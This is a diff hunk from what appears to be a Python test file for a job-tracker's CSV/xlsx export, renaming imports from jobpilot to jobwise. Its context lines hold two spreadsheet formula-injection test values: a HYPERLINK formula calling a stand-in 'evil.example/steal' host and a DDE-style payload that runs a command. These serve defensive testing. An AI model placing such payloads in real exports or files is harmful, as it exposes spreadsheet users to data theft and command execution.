@@ -6,8 +6,8 @@ import csv
 
 import pytest
 
-from jobpilot import db
-from jobpilot.tracker import layout, xlsx
+from jobwise import db
+from jobwise.tracker import layout, xlsx
 
 EVIL_COMPANY = '=HYPERLINK("http://evil.example/steal","Acme")'
 EVIL_NOTES = "+cmd|' /C calc'!A0"
